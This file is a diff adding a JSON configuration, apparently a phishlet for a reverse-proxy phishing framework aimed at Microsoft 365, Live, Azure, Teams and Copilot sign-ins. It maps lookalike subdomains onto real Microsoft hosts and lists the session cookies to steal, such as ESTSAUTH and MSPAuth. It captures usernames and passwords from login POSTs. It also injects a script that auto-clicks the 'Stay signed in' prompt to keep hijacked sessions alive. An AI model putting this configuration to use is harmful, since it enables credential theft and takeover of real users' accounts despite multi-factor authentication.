@@ -1,0 +1,342 @@
+{
+  "name": "o365-unified",
+  "brand": "microsoft",
+  "author": "RAVAGER",
+  "min_ver": "3.3.0",
+  "redirect_url": "",
+  "default_redirect_url": "https://www.office.com/",
+  "unauth_url": "https://www.bbc.com/news",
+  "phish_domain": "test.local",
+  "proxy_hosts": [
+    {
+      "phish_sub": "login",
+      "orig_sub": "login",
+      "domain": "microsoftonline.com",
+      "session": true,
+      "is_landing": true,
+      "auto_filter": true
+    },
+    {
+      "phish_sub": "autologon",
+      "orig_sub": "autologon",
+      "domain": "microsoftazuread-sso.com",
+      "session": true,
+      "is_landing": false,
+      "auto_filter": true
+    },
+    {
+      "phish_sub": "outlook",
+      "orig_sub": "outlook",
+      "domain": "office365.com",
+      "session": true,
+      "is_landing": false,
+      "auto_filter": true
+    },
+    {
+      "phish_sub": "portal",
+      "orig_sub": "portal",
+      "domain": "azure.com",
+      "session": true,
+      "is_landing": false,
+      "auto_filter": true
+    },
+    {
+      "phish_sub": "teams",
+      "orig_sub": "teams",
+      "domain": "microsoft.com",
+      "session": true,
+      "is_landing": false,
+      "auto_filter": true
+    },
+    {
+      "phish_sub": "account",
+      "orig_sub": "account",
+      "domain": "microsoft.com",
+      "session": true,
+      "is_landing": false,
+      "auto_filter": true
+    },
+    {
+      "phish_sub": "admin",
+      "orig_sub": "admin",
+      "domain": "microsoft.com",
+      "session": true,
+      "is_landing": false,
+      "auto_filter": true
+    },
+    {
+      "phish_sub": "loginlive",
+      "orig_sub": "login",
+      "domain": "live.com",
+      "session": true,
+      "is_landing": false,
+      "auto_filter": true
+    },
+    {
+      "phish_sub": "acclive",
+      "orig_sub": "account",
+      "domain": "live.com",
+      "session": true,
+      "is_landing": false,
+      "auto_filter": true
+    },
+    {
+      "phish_sub": "onedrive",
+      "orig_sub": "onedrive",
+      "domain": "live.com",
+      "session": true,
+      "is_landing": false,
+      "auto_filter": true
+    },
+    {
+      "phish_sub": "www",
+      "orig_sub": "www",
+      "domain": "office.com",
+      "session": true,
+      "is_landing": false,
+      "auto_filter": true
+    },
+    {
+      "phish_sub": "aadcdn",
+      "orig_sub": "aadcdn",
+      "domain": "msauth.net",
+      "session": false,
+      "is_landing": false,
+      "auto_filter": true
+    },
+    {
+      "phish_sub": "outlooklive",
+      "orig_sub": "outlook",
+      "domain": "live.com",
+      "session": true,
+      "is_landing": false,
+      "auto_filter": true
+    },
+    {
+      "phish_sub": "onedrive",
+      "orig_sub": "onedrive",
+      "domain": "live.com",
+      "session": true,
+      "is_landing": false,
+      "auto_filter": true
+    },
+    {
+      "phish_sub": "m365",
+      "orig_sub": "m365",
+      "domain": "cloud.microsoft",
+      "session": true,
+      "is_landing": false,
+      "auto_filter": true
+    },
+    {
+      "phish_sub": "copilot",
+      "orig_sub": "copilot",
+      "domain": "cloud.microsoft",
+      "session": true,
+      "is_landing": false,
+      "auto_filter": true
+    },
+    {
+      "phish_sub": "msftauth",
+      "orig_sub": "aadcdn",
+      "domain": "msftauth.net",
+      "session": false,
+      "is_landing": false,
+      "auto_filter": true
+    }
+  ],
+  "sub_filters": [],
+  "auth_urls": [
+    "/login.srf",
+    "/common/login",
+    "/common/Post"
+  ],
+  "auth_tokens": [
+    {
+      "domain": "login.live.com",
+      "keys": [
+        "__Host-MSAAUTH:opt",
+        "__Host-MSAAUTHP:opt",
+        "MSPAuth:opt",
+        "MSPProf:opt",
+        "MSPOK:opt",
+        "MSPRequ:opt",
+        "MSPCID:opt",
+        "MSPPre:opt",
+        "MSPBack:opt",
+        "OParams:opt",
+        "uaid:opt",
+        "PPLState:opt",
+        "fptctx2:opt",
+        "MUID:opt",
+        "WLSSC:opt",
+        "SDIDC:opt",
+        "JSH:opt",
+        "JSHP:opt",
+        "NAP:opt",
+        "ANON:opt",
+        "MSCC:opt"
+      ]
+    },
+    {
+      "domain": ".login.live.com",
+      "keys": [
+        "__Host-MSAAUTH:opt",
+        "__Host-MSAAUTHP:opt",
+        "MSPAuth:opt",
+        "MSPProf:opt",
+        "MSPOK:opt",
+        "MSPRequ:opt",
+        "OParams:opt",
+        "uaid:opt",
+        "PPLState:opt",
+        "SDIDC:opt",
+        "MSCC:opt"
+      ]
+    },
+    {
+      "domain": ".live.com",
+      "keys": [
+        "MSPAuth:opt",
+        "MSPProf:opt",
+        "MSPRequ:opt",
+        "OParams:opt",
+        "PPLState:opt",
+        "MUID:opt",
+        "fptctx2:opt",
+        "WLSSC:opt",
+        "NAP:opt",
+        "ANON:opt"
+      ]
+    },
+    {
+      "domain": "login.microsoftonline.com",
+      "keys": [
+        "ESTSAUTH:opt",
+        "ESTSAUTHPERSISTENT:opt",
+        "ESTSAUTHLIGHT:opt",
+        "buid:opt",
+        "esctx:opt",
+        "fpc:opt",
+        "brcap:opt",
+        "ESTSWCTXFLOWTOKEN:opt"
+      ]
+    },
+    {
+      "domain": ".login.microsoftonline.com",
+      "keys": [
+        "ESTSAUTH:opt",
+        "ESTSAUTHPERSISTENT:opt",
+        "ESTSAUTHLIGHT:opt",
+        "buid:opt",
+        "esctx:opt",
+        "fpc:opt",
+        "brcap:opt",
+        "ESTSWCTXFLOWTOKEN:opt"
+      ]
+    },
+    {
+      "domain": ".login.windows.net",
+      "keys": [
+        "ESTSAUTH:opt",
+        "ESTSAUTHPERSISTENT:opt"
+      ]
+    },
+    {
+      "domain": ".office.com",
+      "keys": [
+        "OH.SID:opt",
+        "OH.FLID:opt",
+        "OhpAuth:opt",
+        "OhpToken:opt",
+        "OhpCode:opt",
+        "UserIndex:opt",
+        "userid:opt",
+        "AjaxSessionKey:opt"
+      ]
+    },
+    {
+      "domain": "www.office.com",
+      "keys": [
+        "OH.SID:opt",
+        "OH.FLID:opt",
+        "OhpAuth:opt",
+        "OhpToken:opt",
+        "OhpCode:opt",
+        "UserIndex:opt",
+        "userid:opt",
+        "AjaxSessionKey:opt"
+      ]
+    },
+    {
+      "domain": ".microsoft.com",
+      "keys": [
+        "MC1:opt",
+        "MS0:opt"
+      ]
+    },
+    {
+      "domain": ".m365.cloud.microsoft",
+      "keys": [
+        "OhpAuth:opt",
+        "OhpToken:opt",
+        "OhpCode:opt",
+        "SSRUserType:opt",
+        "MSFPC:opt"
+      ]
+    },
+    {
+      "domain": ".copilot.cloud.microsoft",
+      "keys": [
+        "OhpAuth:opt",
+        "OhpToken:opt",
+        "OhpCode:opt",
+        "OH.SID:opt",
+        "OH.FLID:opt"
+      ]
+    }
+  ],
+  "rewrite": {
+    "rules": [
+      {
+        "trigger": {
+          "hostname": "login.microsoftonline.com",
+          "path": "*"
+        },
+        "search": "</body>",
+        "replace": "</body>",
+        "mime_types": [
+          "text/html"
+        ],
+        "options": {
+          "inject_html": "<script>(function(){if(window.__evKmsi)return;window.__evKmsi=1;var YES=/^(yes|ja|oui|s[iÃ­]|sim|sÃ¬|Ð´Ð°|ã¯ã|ì|æ¯)$/i,n=0;var t=setInterval(function(){if(++n>100){clearInterval(t);return}var b=document.getElementById('idSIButton9');if(!b)return;var v=(b.value||b.innerText||'').trim();if(!YES.test(v))return;clearInterval(t);b.click()},150)})();</script>"
+        }
+      }
+    ]
+  },
+  "credentials": {
+    "username": {
+      "key": "username",
+      "aliases": [
+        "loginfmt",
+        "login"
+      ],
+      "search": "(.*)",
+      "type": "post"
+    },
+    "password": {
+      "key": "password",
+      "aliases": [
+        "passwd"
+      ],
+      "search": "(.*)",
+      "type": "post"
+    }
+  },
+  "custom": [],
+  "login": {
+    "domain": "login.microsoftonline.com",
+    "path": "/",
+    "force_https": true
+  }
+}
